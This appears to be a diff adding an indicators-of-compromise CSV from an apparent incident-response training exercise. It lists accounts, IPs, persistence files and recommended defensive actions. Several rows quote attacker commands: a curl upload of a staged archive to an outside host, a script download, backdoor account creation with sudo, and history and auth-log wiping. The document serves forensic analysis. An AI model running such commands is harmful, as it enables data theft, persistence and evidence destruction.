@@ -1,0 +1,31 @@
+ioc_id,type,value,source_file,first_seen_utc,first_seen_wat,confidence,relevance,recommended_action
+IOC001,Account,svc-backup,filesystem/var/log/journal_export.log,8/19/2026 1:17,8/19/2026 2:17,High,Unauthorized privileged account creation,Disable account and investigate
+IOC002,Account,support,filesystem/var/log/journal_export.log,8/19/2026 1:12,8/19/2026 2:12,High,Compromised or misused account,Reset credentials and review authentication activity
+IOC003,IP Address,203.0.113.77,filesystem/var/log/journal_export.log,8/19/2026 0:58,8/19/2026 1:58,High,Source of compromise activity and unauthorized access,Block and perform enterprise hunting
+IOC004,IP Address,198.51.100.44,network/dns_queries.log,8/19/2026 1:15,8/19/2026 2:15,High,External download and upload destination,Block and investigate communications
+IOC005,Domain,updates-check.example,network/dns_queries.log,8/19/2026 1:15,8/19/2026 2:15,High,Suspicious infrastructure used during compromise,Block and hunt across environment
+IOC006,URL,http://198.51.100.44:8080/health-check.sh,network/proxy_transactions.log,8/19/2026 1:15,8/19/2026 2:15,High,Malicious script download location,Search proxy and endpoint telemetry
+IOC007,URL,http://198.51.100.44:8080/upload,network/proxy_transactions.log,8/19/2026 1:29,8/19/2026 2:29,High,Confirmed outbound upload destination,Block and investigate transfers
+IOC008,File,/var/tmp/.cache/health-check.sh,filesystem/var/tmp/.cache/health-check.sh.sanitized.txt,8/19/2026 1:15,8/19/2026 2:15,High,Primary malicious collection script,Preserve evidence and remove
+IOC009,Cron,/etc/cron.d/system-health,filesystem/etc/cron.d/system-health,8/19/2026 1:20,8/19/2026 2:20,High,Unauthorized persistence mechanism,Remove after preservation
+IOC010,Systemd Service,system-health.service,filesystem/etc/systemd/system/system-health.service,8/19/2026 1:22,8/19/2026 2:22,High,Unauthorized persistence mechanism,Disable and remove
+IOC011,SSH Key Comment,ops-backup@temp,filesystem/home/svc-backup/.ssh/authorized_keys,8/19/2026 1:18,8/19/2026 2:18,High,Unauthorized SSH persistence key,Hunt across environment
+IOC012,SSH Fingerprint,SHA256:TRNG8CzZ4nTrainingFingerprint,filesystem/var/log/auth.log,8/19/2026 1:42,8/19/2026 2:42,High,Successful unauthorized SSH authentication,Hunt for reuse
+IOC013,Directory,/tmp/stage,filesystem/var/tmp/.cache/health-check.sh.sanitized.txt,8/19/2026 1:27,8/19/2026 2:27,High,Data staging location,Review staged artefacts
+IOC014,Archive,hostbundle_20260819_012700.tgz,filesystem/tmp/stage/hostbundle_20260819_012700.tgz.manifest.txt,8/19/2026 1:27,8/19/2026 2:27,High,Sensitive data archive,Assess exposure and rotate secrets
+IOC015,Archive Pattern,hostbundle_*.tgz,filesystem/var/tmp/.cache/health-check.sh.sanitized.txt,8/19/2026 1:29,8/19/2026 2:29,High,Repeated staging and transfer artifact,Hunt across servers
+IOC016,Process,/bin/bash /var/tmp/.cache/health-check.sh --watch,volatile/ps_aux_20260819_0218UTC.txt,8/19/2026 1:22,8/19/2026 2:22,High,Active malicious process,Terminate and investigate
+IOC017,Process,/usr/bin/curl -sS -m 15 -F file=@/tmp/stage/hostbundle_20260819_021800.tgz http://198.51.100.44:8080/upload,volatile/ps_aux_20260819_0218UTC.txt,8/19/2026 2:18,8/19/2026 3:18,High,Active exfiltration process,Hunt for similar command execution
+IOC018,Command,"useradd -m -s /bin/bash -c ""System Backup Service"" svc-backup",filesystem/home/support/.bash_history.recovered.txt,8/19/2026 1:17,8/19/2026 2:17,High,Unauthorized account creation activity,Investigate account creation
+IOC019,Command,usermod -aG sudo svc-backup,filesystem/home/support/.bash_history.recovered.txt,8/19/2026 1:18,8/19/2026 2:18,High,Privilege escalation preparation,Review sudo modifications
+IOC020,Command,curl -fsSL http://198.51.100.44:8080/health-check.sh -o /var/tmp/.cache/health-check.sh,filesystem/home/support/.bash_history.recovered.txt,8/19/2026 1:15,8/19/2026 2:15,High,Malicious tool download,Hunt across endpoints
+IOC021,File,/home/svc-backup/.ssh/authorized_keys,filesystem/home/svc-backup/.ssh/authorized_keys,8/19/2026 1:18,8/19/2026 2:18,High,SSH persistence artifact,Remove and investigate
+IOC022,IP Address,192.0.2.90,filesystem/var/log/auth.log.1,8/18/2026 22:10,8/18/2026 23:10,Medium,Failed login activity,Monitor and investigate
+IOC023,IP Address,192.0.2.55,filesystem/var/log/apache2/access.log,8/19/2026 1:06,8/19/2026 2:06,Low,Internet scanning activity,Document as background noise
+IOC024,Command,history -c,filesystem/home/support/.bash_history.recovered.txt,8/19/2026 1:39,8/19/2026 2:39,High,Anti-forensic activity,Document evidence destruction
+IOC025,Command,rm -f /home/support/.bash_history,filesystem/home/support/.bash_history.recovered.txt,8/19/2026 1:39,8/19/2026 2:39,High,Anti-forensic activity,Document evidence destruction
+IOC026,Command,truncate -s 0 /var/log/auth.log,filesystem/var/log/journal_export.log,8/19/2026 1:41,8/19/2026 2:41,High,Authentication log tampering,Document anti-forensic behavior
+IOC027,File,/etc/ssh/ssh_host_ed25519_key,filesystem/tmp/stage/hostbundle_20260819_012700.tgz.manifest.txt,8/19/2026 1:27,8/19/2026 2:27,High,Sensitive SSH host key staged,Rotate SSH host keys
+IOC028,File,/var/www/html/inventory/config/database.php,filesystem/tmp/stage/hostbundle_20260819_012700.tgz.manifest.txt,8/19/2026 1:27,8/19/2026 2:27,High,Sensitive application configuration staged,Rotate database credentials
+IOC029,File,/var/www/html/inventory/config/app.env,filesystem/tmp/stage/hostbundle_20260819_012700.tgz.manifest.txt,8/19/2026 1:27,8/19/2026 2:27,High,Sensitive application secrets staged,Rotate secrets and tokens
+IOC030,File,/home/support/.bash_history,filesystem/tmp/stage/hostbundle_20260819_012700.tgz.manifest.txt,8/19/2026 1:27,8/19/2026 2:27,High,Administrative command history staged,Assess data exposure
